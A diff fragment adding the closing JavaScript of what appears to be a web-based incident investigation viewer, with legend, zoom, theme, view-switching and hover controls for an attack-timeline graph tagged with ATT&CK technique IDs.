+    r.appendChild(el('td', null, STRENGTH[n.strength])); r.appendChild(el('td', null, n.mitreIds.join(', ')));
+    function go() { setTab('graph'); select(n.id, true); render(); }
+    r.addEventListener('click', go); r.addEventListener('keydown', function (e) { if (e.key === 'Enter') go(); });
+    tb.appendChild(r);
+  });
+  t.appendChild(tb); wrap.appendChild(t);
+}
+
+// ---------- legend ----------
+function buildLegend() {
+  var lg = $('legend'); lg.textContent = '';
+  var r1 = el('div', 'row'); LANES.forEach(function (l) {
+    var it = el('span', 'item'); var m = sv('svg', { width: 22, height: 22, viewBox: '-11 -11 22 22' }); var s = shape({ lane: l.key }); s.setAttribute('class', 'node n-' + l.key); m.appendChild(s);
+    it.appendChild(m); it.appendChild(document.createTextNode(l.label)); r1.appendChild(it);
+  }); lg.appendChild(r1);
+  var r2 = el('div', 'row');
+  [['edge s3', 'Strong: exact match or the same record'], ['edge s2', 'Medium: probable, closest time'], ['edge s1', 'Weak: time window only or several IPs'], ['edge bridge s3', 'Bridged over hidden items (\u22EF)']].forEach(function (e) {
+    var it = el('span', 'item'); var m = sv('svg', { width: 34, height: 10 }); m.appendChild(sv('path', { class: e[0], d: 'M1,5 H33' })); it.appendChild(m); it.appendChild(document.createTextNode(e[1])); r2.appendChild(it);
+  });
+  var wk = el('span', 'item'); var wm = sv('svg', { width: 26, height: 26, viewBox: '-13 -13 26 26' }); wm.appendChild(sv('circle', { r: 12, style: 'fill:none;stroke:var(--ink-2);stroke-dasharray:2 2' })); wk.appendChild(wm); wk.appendChild(document.createTextNode('Dashed ring: weak item')); r2.appendChild(wk);
+  lg.appendChild(r2);
+  var r3 = el('div', 'row'); r3.appendChild(el('span', null, 'ATT&CK bars:'));
+  [['rib-strong', 'Confirmed'], ['rib-mid', 'Likely'], ['rib-hint', 'Hint or not tied to the attacker']].forEach(function (b) {
+    var it = el('span', 'item'); var m = sv('svg', { width: 26, height: 10 }); m.appendChild(sv('rect', { class: b[0], x: 1, y: 1, width: 24, height: 8, rx: 2 })); it.appendChild(m); it.appendChild(document.createTextNode(b[1])); r3.appendChild(it);
+  });
+  r3.appendChild(el('span', null, 'Gaps between steps show the real time between them (+9 min).'));
+  lg.appendChild(r3);
+}
+
+// ---------- controls ----------
+function markButtons() {
+  document.querySelectorAll('[data-preset]').forEach(function (b) { b.setAttribute('aria-pressed', String(b.dataset.preset === S.preset)); });
+  $('vManager').setAttribute('aria-pressed', String(S.view === 'manager')); $('vAnalyst').setAttribute('aria-pressed', String(S.view === 'analyst'));
+  $('tGraph').setAttribute('aria-pressed', String(S.tab === 'graph')); $('tTable').setAttribute('aria-pressed', String(S.tab === 'table'));
+}
+function setTab(t) { S.tab = t; $('graphView').hidden = t !== 'graph'; $('tableView').hidden = t !== 'table'; markButtons(); }
+function setView(v, keepPreset) {
+  S.view = v; store('nh.view', v); document.body.classList.toggle('manager', v === 'manager');
+  document.body.classList.toggle('no-filters', v === 'manager'); $('story').open = v === 'manager';
+  if (!keepPreset) preset(v === 'manager' ? 'core' : 'all');
+  render(); if (S.sel) select(S.sel, false);
+}
+var THEMES = ['system', 'light', 'dark'];
+function setTheme(t) { document.documentElement.setAttribute('data-theme', t); store('nh.theme', t); $('themeBtn').textContent = 'Theme: ' + t.charAt(0).toUpperCase() + t.slice(1); }
+function zoomTo(z, anchorX) {
+  var sc = $('graphScroll'), old = S.zoom; S.zoom = Math.max(0.3, Math.min(3, z));
+  var ax = anchorX === undefined ? sc.clientWidth / 2 : anchorX, worldX = (sc.scrollLeft + ax - LABEL_W) / old;
+  render(); sc.scrollLeft = Math.max(0, worldX * S.zoom + LABEL_W - ax);
+}
+function fit() {
+  var sc = $('graphScroll'), z = S.zoom; S.zoom = 1; var w = layout(current.list).width - LABEL_W - 60; S.zoom = z;
+  zoomTo(w > 0 ? (sc.clientWidth - LABEL_W - 60) / w : 1, 0); sc.scrollLeft = 0;
+}
+document.querySelectorAll('[data-preset]').forEach(function (b) { b.addEventListener('click', function () { preset(b.dataset.preset); render(); }); });
+$('vManager').addEventListener('click', function () { setView('manager'); });
+$('vAnalyst').addEventListener('click', function () { setView('analyst'); });
+$('themeBtn').addEventListener('click', function () { var t = document.documentElement.getAttribute('data-theme'); setTheme(THEMES[(THEMES.indexOf(t) + 1) % 3]); });
+$('printBtn').addEventListener('click', function () { window.print(); });
+$('filtersBtn').addEventListener('click', function () {
+  if (window.innerWidth < 1280) document.body.classList.toggle('filters-open'); else document.body.classList.toggle('no-filters');
+});
+$('zIn').addEventListener('click', function () { zoomTo(S.zoom * 1.25); });
+$('zOut').addEventListener('click', function () { zoomTo(S.zoom / 1.25); });
+$('z100').addEventListener('click', function () { zoomTo(1); });
+$('zFit').addEventListener('click', fit);
+$('tGraph').addEventListener('click', function () { setTab('graph'); });
+$('tTable').addEventListener('click', function () { setTab('table'); });
+var sc = $('graphScroll');
+sc.addEventListener('scroll', syncLabels);
+sc.addEventListener('wheel', function (e) {
+  if (e.ctrlKey) { e.preventDefault(); zoomTo(S.zoom * (e.deltaY < 0 ? 1.15 : 1 / 1.15), e.clientX - sc.getBoundingClientRect().left); }
+  else if (!e.shiftKey && Math.abs(e.deltaY) > Math.abs(e.deltaX) && sc.scrollWidth > sc.clientWidth) { e.preventDefault(); sc.scrollLeft += e.deltaY; }
+}, { passive: false });
+var drag = null;
+sc.addEventListener('mousedown', function (e) { if (e.button !== 0 || e.target.closest('.node')) return; drag = { x: e.clientX, y: e.clientY, l: sc.scrollLeft, t: sc.scrollTop }; sc.classList.add('dragging'); });
+window.addEventListener('mousemove', function (e) { if (!drag) return; sc.scrollLeft = drag.l - (e.clientX - drag.x); sc.scrollTop = drag.t - (e.clientY - drag.y); });
+window.addEventListener('mouseup', function () { drag = null; sc.classList.remove('dragging'); });
+var svgEl = $('graph');
+svgEl.addEventListener('mouseover', function (e) { var g = e.target.closest('.node'); if (!g || !g.dataset.id) return; S.hover = g.dataset.id; applyHover(); showTip(byId[g.dataset.id], e); });
+svgEl.addEventListener('mousemove', function (e) { if (!$('tip').hidden) moveTip(e); });
+svgEl.addEventListener('mouseout', function (e) { var g = e.target.closest('.node'); if (!g) return; S.hover = null; $('tip').hidden = true; applyHover(); });
+svgEl.addEventListener('click', function (e) { var g = e.target.closest('.node'); if (!g || !g.dataset.id) return; select(g.dataset.id, false); render(); });
+document.addEventListener('keydown', function (e) { if (e.key === 'Escape' && S.sel) { S.sel = null; closeInspector(); render(); } });
+window.addEventListener('beforeprint', function () { $('story').open = true; });
+
+// ---------- start ----------
+setTheme(store('nh.theme') || 'system');
+buildHeader(); buildLegend();
+setView(store('nh.view') === 'manager' ? 'manager' : 'analyst');
+})();
+</script>
+</body>
+</html>
